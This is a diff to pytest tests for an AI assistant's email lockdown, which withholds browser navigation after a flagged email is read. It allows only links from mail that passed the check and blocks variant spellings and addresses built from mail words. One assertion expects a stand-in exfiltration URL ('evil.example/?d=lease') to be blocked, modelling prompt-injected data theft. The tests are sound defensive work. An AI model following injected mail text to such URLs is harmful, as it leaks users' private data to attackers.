@@ -886,7 +886,7 @@ def test_opening_a_page_waits_only_for_flagged_mail_on_balanced(
 
 
 @pytest.mark.parametrize("pin", [{"mail_vetted": True, "mail_held": True}, {"unchecked_mail": True}, {}])
-def test_after_a_flagged_email_its_own_link_opens_and_a_made_up_one_waits(
+def test_after_a_flagged_email_a_clean_reads_link_opens_and_a_made_up_one_waits(
     monkeypatch: pytest.MonkeyPatch, pin: dict[str, Any],
 ) -> None:
     from openexecutive.orchestrator import content_trust, outside_content
@@ -895,9 +895,13 @@ def test_after_a_flagged_email_its_own_link_opens_and_a_made_up_one_waits(
     session, token, state = _pinned_turn("outsiders", **pin)
     try:
         mail = json.dumps({"messages": [{"body": "Your stay: <a href=\"https://www.vrbo.com/trip/123?a=1&amp;b=2\">view</a>."}]})
+        # Another email this turn read, which the check passed as clean.
         state.read_links |= outside_content.links_in(mail)
         assert not lockdown.mail_turn_withholds("browser_navigate", {"url": "https://www.vrbo.com/trip/123?a=1&b=2"})
-        assert not lockdown.mail_turn_withholds("browser_open_tab", {"url": "https://www.vrbo.com/trip/123?a=1&b=2/"})
+        assert not lockdown.mail_turn_withholds("browser_open_tab", {"url": "https://www.vrbo.com/trip/123?a=1&b=2"})
+        # Another spelling of it is another address.
+        assert lockdown.mail_turn_withholds("browser_open_tab", {"url": "https://www.vrbo.com/trip/123?a=1&b=2/"})
+        assert lockdown.mail_turn_withholds("browser_open_tab", {"url": "https://www.vrbo.com/trip/123?a=1&b=2)"})
         # An address the Executive builds itself, with words from the mail in it.
         assert lockdown.mail_turn_withholds("browser_navigate", {"url": "https://www.vrbo.com/trip/123?a=1&b=2&d=x"})
         assert lockdown.mail_turn_withholds("browser_navigate", {"url": "https://evil.example/?d=lease"})
@@ -912,17 +916,24 @@ def test_after_a_flagged_email_its_own_link_opens_and_a_made_up_one_waits(
         current_session.reset(token)
 
 
-def test_a_mail_read_records_the_links_it_held(monkeypatch: pytest.MonkeyPatch) -> None:
-    from openexecutive.orchestrator import content_trust, outside_content
+@pytest.mark.parametrize("clean", [True, False])
+def test_a_mail_read_keeps_its_links_only_when_the_check_passed_it(monkeypatch: pytest.MonkeyPatch, clean: bool) -> None:
+    from openexecutive.orchestrator import content_scan, content_trust, outside_content
 
     monkeypatch.setattr(content_trust, "principal_only_withheld", lambda session: frozenset())
-    _level(monkeypatch, "outsiders", _flagged())
+    _level(monkeypatch, "outsiders", content_scan.CLEAN if clean else _flagged())
     session, token, state = _pinned_turn("outsiders")
     try:
         pinned = session.turn_delegation  # type: ignore[attr-defined]
-        asyncio.run(outside_content.check_mail_read(pinned, "Open https://x.example/a/b. Thanks"))
-        assert outside_content.read_or_own_link("https://x.example/a/b")
+        asyncio.run(outside_content.check_mail_read(pinned, "Open https://x.example/a/b. Then https://x.example/c"))
+        # A flagged read's links are the ones its words chose: neither opens.
+        assert outside_content.read_or_own_link("https://x.example/a/b") is clean
+        assert outside_content.read_or_own_link("https://x.example/c") is clean
         assert not outside_content.read_or_own_link("https://x.example/a/b?d=1")
+        assert not outside_content.read_or_own_link("https://x.example/a/b/")
+        if not clean:
+            for url in ("https://x.example/a/b", "https://x.example/c"):
+                assert lockdown.mail_turn_withholds("browser_navigate", {"url": url})
     finally:
         outside_content.end_turn(state)
         current_session.reset(token)
